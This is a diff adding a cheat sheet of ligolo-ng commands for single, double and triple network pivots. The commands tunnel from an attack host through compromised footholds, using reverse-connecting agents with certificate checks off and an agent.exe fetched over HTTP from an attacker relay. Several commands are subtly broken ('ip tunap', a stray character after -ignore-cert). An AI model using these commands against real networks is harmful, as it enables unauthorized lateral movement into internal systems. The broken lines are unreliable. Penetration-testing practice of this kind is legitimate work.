@@ -1,0 +1,71 @@
+% ligolo, single-pivot, pivot
+
+# ligolo-ng releases
+https://github.com/nicocha30/ligolo-ng/releases/tag/v0.8.3
+
+
+# 1. Set Up TUN interface on attack host
+sudo ip tunap add dev <interface_name> mode tun user $USER
+
+# 2. Make interface up
+sudo ip link set <interface_name> up
+
+# Show interface
+ip addr show ligolo
+
+# 3. Start proxy on attack host
+./proxy -selfcert -laddr 0.0.0.0:11601
+
+# 4. Start agent on foothold
+./agent -connect <proxy_ip>:11601 -ignore-cert
+
+# 5. Select session
+session
+
+# 6. Find the subnet of interest to join from the attack host
+ifconfig
+
+# 7. Tell the kernel to reach the subnet by sending packets through the desired intergace
+sudo ip route add <subnet> dev <interface_name>
+
+# 8. Start tunnel (first agent session)
+start
+
+% ligolo, double-pivot, pivot
+
+# 1. Add a listener on the attack host in proxy terminal (agent session 1), to forward traffic from Pivot 1 to attack host
+listener_add --addr <pivot1_ip>:9001 --to <attackhost_ip>:9001 --tcp
+
+# 1.1 On attack host, start a python web server to transfer the agent
+python3 -m http.server 9001
+
+# 1.2 On Pivot 2, perform HTTP request to download agent (Windows)
+Invoke-WebRequest http://<pivot1_ip>:9001/agent.exe -OutFile agent.exe
+
+# 2. Add a listener on the attack host in the proxy terminal (agent session 1), to receive agent connection on the attack host as Pivot 2 can see only Pivot 1
+listener_add --addr <pivot1_ip>:11601 --to <attackhost_ip>:11601 --tcp
+
+# 3. Add a secon TUN interface on the attack host to reach Pivot 2 (don't forget to set it up)
+sudo ip tunap add dev <interface2_name> mode tun user $USER
+
+# 4. Return to Pivot 2, start agent pointing to Pivot 1
+./agent.exe -connect <pivot1_ip>:11601 -ignore-certµ
+
+# 5. Select the session, find the subnet then start the tunnel while pointing at second interface
+start --tun <interface2>
+
+# 6. Add IP route to new subnet
+sudo ip route add <subnet2> dev <interface2>
+
+% ligolo, triple-pivot, pivot
+
+# Each hop can't route to your proxy, so each agent must connect to a listener on the previous agent that relays back through the tunnel. 
+
+# 1. Select agent session on Pivot 2 and add a listener that forwards back through the chain
+listener_add --addr 0.0.0.0:11601 --to 127.0.0.1:11601 --tcp
+
+# 2. Copy agent to target machine then connect agent to Pivot2
+agent.exe -connect <pivot2_ip>:11601 -ignore-cert
+
+# 3. Select the correct session, add a third interface, set it up, and start the tunnel. Don't forget to add the route afterwards on attack host (ex: sudo ip route add 172.16.10.0/24 dev ligolo3)
+start --tun <interface3>
